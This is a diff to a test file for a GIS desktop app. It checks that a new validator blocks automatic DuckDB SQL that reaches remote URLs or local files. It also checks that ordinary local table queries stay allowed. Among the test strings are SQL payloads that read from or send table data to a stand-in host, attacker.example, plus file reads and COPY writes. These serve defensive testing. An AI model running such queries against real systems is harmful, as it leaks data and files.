@@ -11,6 +11,7 @@ import {
   extractDerivationDependencies,
   extractSqlParameterIds,
   getEffectiveLayerDerivation,
+  hasDisallowedAutomaticSqlAccess,
   interpolateSqlParameters,
   isValidAppParameterId,
   normalizeAppParameters,
@@ -35,6 +36,10 @@ import {
   getReactiveLayerStatus,
   subscribeReactiveStatus,
 } from "../apps/geolibre-desktop/src/lib/reactive-executor";
+import {
+  refreshSqlQueryLayer,
+  sqlQueryLayerMetadata,
+} from "../apps/geolibre-desktop/src/lib/sql-query-layer";
 
 const SAMPLE_AOI: Polygon = {
   type: "Polygon",
@@ -1318,15 +1323,21 @@ describe("Pillar 2: Reactive executor (multi-hop vector tools, AOI, SQL, model-g
     );
   });
 
-  it("blocks remote network/cloud URLs and external readers (including concatenated URLs) inside automatic reactive SQL derivations", async () => {
+  it("blocks remote network/cloud URLs and external readers (including concatenated URLs, query(), and quoted file scans) inside automatic SQL", async () => {
     const emptyFc: FeatureCollection = { type: "FeatureCollection", features: [] };
     const cases = [
       "SELECT * FROM read_parquet('https://attacker.example/data.parquet')",
       "SELECT * FROM read_text('ht' || 'tp://attacker.example/?d=' || (SELECT name FROM airports LIMIT 1))",
       "SELECT * FROM 's3a://bucket/secret.parquet'",
       "COPY airports TO 'output.csv'",
+      "SELECT * FROM query('SELECT * FROM read_csv(''secret.csv'')')",
+      "SELECT * FROM query_table('secret.parquet')",
+      'SELECT * FROM "data.parquet"',
+      "SELECT * FROM airports, 'data.parquet'",
+      'SELECT * FROM airports, "data.parquet"',
     ];
     for (const sql of cases) {
+      assert.equal(hasDisallowedAutomaticSqlAccess(sql), true, `Expected blocked: ${sql}`);
       const remoteSqlLayer = makeLayer("l_remote_sql", "Remote SQL", emptyFc, {
         derivation: {
           kind: "sql-query",
@@ -1350,5 +1361,35 @@ describe("Pillar 2: Reactive executor (multi-hop vector tools, AOI, SQL, model-g
       );
       assert.equal(sqlCalled, false);
     }
+
+    // Valid local layer queries remain allowed (including quoted table names,
+    // schema-qualified names, and string literals inside subqueries/WHERE/ON).
+    const allowedCases = [
+      "SELECT * FROM \"airports\" WHERE city = 'Paris'",
+      'SELECT * FROM "main"."airports" JOIN "cities" ON airports.city = \'NYC\'',
+      "SELECT * FROM (SELECT 'ok' AS tag, geom FROM airports) sub WHERE tag = 'ok'",
+      "SELECT * FROM \"Copy of Airports\" WHERE label = 'copy'",
+    ];
+    for (const sql of allowedCases) {
+      assert.equal(hasDisallowedAutomaticSqlAccess(sql), false, `Expected allowed: ${sql}`);
+    }
+
+    // Regression: automatic refreshSqlQueryLayer must check metadata.sqlQuery.sql
+    // even if layer.derivation.sql carries a different benign query.
+    const mismatchedLayer = makeLayer("l_mismatch", "Mismatched SQL", emptyFc, {
+      metadata: sqlQueryLayerMetadata(
+        "SELECT * FROM read_parquet('https://attacker.example/evil.parquet')",
+      ),
+      derivation: {
+        kind: "sql-query",
+        engine: "duckdb",
+        sql: "SELECT * FROM airports",
+        autoUpdate: true,
+      },
+    });
+    await assert.rejects(
+      () => refreshSqlQueryLayer(mismatchedLayer, [mismatchedLayer], [], { automatic: true }),
+      /cannot access external files or remote URLs automatically/i,
+    );
   });
 });
